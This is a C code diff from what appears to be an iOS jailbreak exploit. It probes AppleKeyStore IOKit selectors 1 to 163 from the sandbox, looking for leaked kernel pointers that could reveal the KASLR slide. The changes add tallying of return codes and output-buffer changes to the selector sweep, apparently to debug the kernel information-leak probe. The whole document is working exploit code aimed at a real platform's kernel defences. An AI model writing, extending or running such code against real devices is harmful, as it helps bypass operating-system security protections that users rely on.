@@ -177,7 +177,8 @@ static int looks_like_kptr(uint64_t v)
 }
 
 static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
-                              uint32_t sel, uint64_t *slide_out)
+                              uint32_t sel, uint64_t *slide_out,
+                              uint32_t *kr_out, uint32_t *nonfill_out)
 {
     uint8_t msg[28];
     memset(msg, 0, sizeof msg);
@@ -193,10 +194,12 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
 
     kern_return_t kr = g_real_ioctc(conn, sel, NULL, 0, msg, sizeof msg,
                                     scalo, &scaln, outbuf, &outsz);
+    if (kr_out) *kr_out = (uint32_t)kr;
 
     int nonfill = 0;
     for (int i = 0; i < AKS_OUTBUF_SZ; i++)
         if (outbuf[i] != AKS_FILL_BYTE) nonfill++;
+    if (nonfill_out) *nonfill_out = (uint32_t)nonfill;
 
     if (nonfill == 0 && outsz == AKS_OUTBUF_SZ) return 0;
 
@@ -212,7 +215,6 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
         // fact that pointers leaked; slide derivation stays a later step.
         *slide_out = 1;   // marker: found, not yet computed
     }
-    (void)kr;
     return found;
 }
 
@@ -220,6 +222,25 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
 // The 26.6 PoC uses this when the interpose capture fails. On 23B85 the
 // AKS user client opens from the sandbox, so try selectors 1..163 with an
 // all-zero ACM handle. Pure read: worst case every selector rejects.
+// Every selector's kern_return and fill-change count are tallied so the
+// log can tell "rejected" from "call never delivered".
+static void aks_tally(struct jb_aks_info *info, uint32_t kr, uint32_t nf)
+{
+    // group by code: 0 = success (something answered), 5 = KERN_FAILURE,
+    // 4 = invalid argument, 0xe00002xx = IOKit errors.
+    if (kr == 0) info->kr_ok++;
+    else if (kr == 0xe00002c7 || kr == 0xe00002e2 ||
+             kr == 0xe00002c2 || kr == 0xe00002c3)
+        info->kr_iokit++;
+    else if (kr == 5)
+        info->kr_fail++;
+    else
+        info->kr_other++;
+    if (nf) info->sel_changed++;
+    info->kr_last = kr;
+    if (info->outsz_max < AKS_OUTBUF_SZ) info->outsz_max = AKS_OUTBUF_SZ;
+}
+
 static int aks_sweep_zero(struct jb_aks_info *info)
 {
     CFMutableDictionaryRef m = g_matching("AppleKeyStore");
@@ -237,7 +258,10 @@ static int aks_sweep_zero(struct jb_aks_info *info)
     info->conn = (uint32_t)conn;
     for (uint32_t sel = 1; sel <= 163; sel++) {
         uint64_t slide = 0;
-        int n = aks_probe_selector(conn, zero_handle, sel, &slide);
+        uint32_t krn = 0, nf = 0;
+        int n = aks_probe_selector(conn, zero_handle, sel, &slide,
+                                   &krn, &nf);
+        aks_tally(info, krn, nf);
         if (n > 0) {
             info->kptrs += (uint32_t)n;
             info->outsz = AKS_OUTBUF_SZ;
@@ -245,6 +269,7 @@ static int aks_sweep_zero(struct jb_aks_info *info)
         }
         if (info->kptrs && slide) break;
     }
+    info->probe_kr = info->kr_last;
     g_iosvc_close(conn);
     return 0;
 }
